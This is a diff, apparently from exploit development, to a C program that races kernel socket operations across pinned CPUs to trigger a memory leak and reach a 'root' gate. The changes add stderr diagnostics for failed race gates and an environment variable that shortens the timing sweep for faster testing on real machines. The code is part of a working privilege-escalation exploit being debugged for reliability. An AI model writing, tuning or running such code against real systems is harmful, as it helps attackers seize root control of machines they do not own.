@@ -947,6 +947,33 @@ out:
     return NULL;
 }
 
+/* 9.683（ExtractKit）: 门禁取证。384 组静默失败时无法判断卡在哪一道门，这里每组
+ * 失败打一行原因码：前 GATE_LOG_HEAD 组全打，之后每 32 组打一次。只写 stderr，
+ * 不参与任何判定。 */
+static unsigned int g_gate_misses;
+static unsigned int g_leak_tries, g_leak_err, g_leak_nohazard;
+#define GATE_LOG_HEAD 8U
+static void gate_log(unsigned int attempt, int err, bool morphed,
+                     bool candidate_gate, bool usable_gate, bool root_gate,
+                     bool connected, unsigned int ooo, unsigned int ooo_after,
+                     unsigned int rmem, unsigned int backlog, int post_err,
+                     int mem_err, bool v_done, bool infl_sampled,
+                     bool infl_at_v, bool l_before_v)
+{
+    unsigned int n = g_gate_misses++;
+
+    if (n >= GATE_LOG_HEAD && (n & 31U) != 0)
+        return;
+    fprintf(stderr,
+            "[!] gate a=%u err=%d morph=%d cand=%d usable=%d root=%d conn=%d "
+            "ooo=%u/%u rmem=%u bl=%u post_err=%d mem_err=%d vdone=%d "
+            "infl=%d/%d lbv=%d miss=%u\n",
+            attempt, err, morphed ? 1 : 0, candidate_gate ? 1 : 0,
+            usable_gate ? 1 : 0, root_gate ? 1 : 0, connected ? 1 : 0, ooo,
+            ooo_after, rmem, backlog, post_err, mem_err, v_done ? 1 : 0,
+            infl_sampled ? 1 : 0, infl_at_v ? 1 : 0, l_before_v ? 1 : 0, n);
+}
+
 static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter,
                     int old_cpu, int morph_cpu, int v_cpu, int q_cpu,
                     struct race_result *res)
@@ -972,12 +999,15 @@ static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter
         bool old_started = false, v_started = false, q_started = false;
         bool v_joined = false, q_joined = false, old_joined = false;
         bool morphed = false, lanes_done = false;
-        bool candidate_gate, usable_gate, root_gate, connected;
+        bool candidate_gate = false, usable_gate = false;
+        bool root_gate = false, connected = false;
         uint16_t vport = (uint16_t)(BASE_PORT + cfg->port_offset +
                                     attempt - 1U);
         uint16_t qport = (uint16_t)(BASE_PORT + PORT_GAP +
                                     cfg->port_offset + attempt - 1U);
 
+        memset(&vl, 0, sizeof(vl));
+        memset(&ql, 0, sizeof(ql));
         memset(&unspec, 0, sizeof(unspec));
         unspec.sa_family = AF_UNSPEC;
         if (pin_cpu(morph_cpu) != 0)
@@ -1004,8 +1034,6 @@ static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter
         atomic_init(&old.armed, 0);
         atomic_init(&old.done, 0);
         atomic_init(&old.error, 0);
-        memset(&vl, 0, sizeof(vl));
-        memset(&ql, 0, sizeof(ql));
         atomic_init(&vl.ready, 0);
         atomic_init(&vl.go, 0);
         atomic_init(&vl.cancel, 0);
@@ -1141,6 +1169,10 @@ static int run_race(const struct race_cfg *cfg, const struct sock_filter *filter
         return 0;
 
 round_done:
+        gate_log(attempt, err, morphed, candidate_gate, usable_gate, root_gate,
+                 connected, ooo, ooo_after, rmem, backlog, post_err, mem_err,
+                 ql.v_done, ql.peer_inflight_sampled, ql.peer_inflight_at_v,
+                 ql.l_before_v);
         if (v_started && !v_joined) {
             atomic_store_explicit(&vl.cancel, 1, memory_order_release);
             atomic_store_explicit(&vl.go, 1, memory_order_release);
@@ -1345,6 +1377,7 @@ static bool run_leak_stage(struct leak_stage *st, unsigned int stage_index,
     atomic_init(&st->arg.release, 0);
     atomic_init(&st->arg.error, 0);
 
+    g_leak_tries++;
     cfg.attempts = 1;
     cfg.delay_us = leak_delay_us[stage_index % LEAK_MAX_STAGES];
     cfg.port_offset = (uint16_t)((stage_index & 0x3ffU) * 32U);
@@ -1377,10 +1410,16 @@ static bool run_leak_stage(struct leak_stage *st, unsigned int stage_index,
     err = run_race(&cfg, filter, old_cpu, morph_cpu, v_cpu, q_cpu,
                    &st->race);
     if (err) {
+        if (g_leak_err < GATE_LOG_HEAD || (g_leak_err & 31U) == 0)
+            fprintf(stderr, "[!] leak race err=%d a=%u\n", err, stage_index);
+        g_leak_err++;
         cleanup_leak_miss(st);
         return false;
     }
     if (!st->race.hazardous) {
+        if (g_leak_nohazard < GATE_LOG_HEAD || (g_leak_nohazard & 31U) == 0)
+            fprintf(stderr, "[!] leak race no hazard a=%u\n", stage_index);
+        g_leak_nohazard++;
         cleanup_leak_miss(st);
         return false;
     }
@@ -1697,7 +1736,18 @@ int main(int argc, char **argv)
         static const uint64_t sweep_qlags[4] = { 0, 2000, 10000, 50000 };
         static const uint64_t sweep_vlags[3] = { 0, 2000, 20000 };
 
-    for (i = 0; i < 384U && !stopping(); i++) {
+    /* 9.683（ExtractKit）: UAR_LEAK_SWEEP_MAX 可缩短横扫，用于在真机上快速
+     * 区分「门禁全灭」与「时序未收敛」；默认仍是完整 384 组。 */
+    unsigned int sweep_max = 384U;
+    {
+        const char *sm = getenv("UAR_LEAK_SWEEP_MAX");
+        long sv = sm != NULL && *sm != 0 ? strtol(sm, NULL, 10) : 0;
+
+        if (sv > 0 && sv < (long)sweep_max)
+            sweep_max = (unsigned int)sv;
+    }
+
+    for (i = 0; i < sweep_max && !stopping(); i++) {
         int oc = old_cpu, mc = morph_cpu, vc = v_cpu, qc = q_cpu;
         int rot = i & 3;
         unsigned int tidx = (i * 97U) % 960U;
@@ -1739,6 +1789,11 @@ int main(int argc, char **argv)
             break;
         }
     }
+    if (!leaked)
+        printf("[!] leak sweep exhausted: tries=%u race_err=%u no_hazard=%u "
+               "max=%u gate_miss=%u\n",
+               g_leak_tries, g_leak_err, g_leak_nohazard, sweep_max,
+               g_gate_misses);
     }
     if (!leaked) {
         printf("LEAK_FAIL\n");
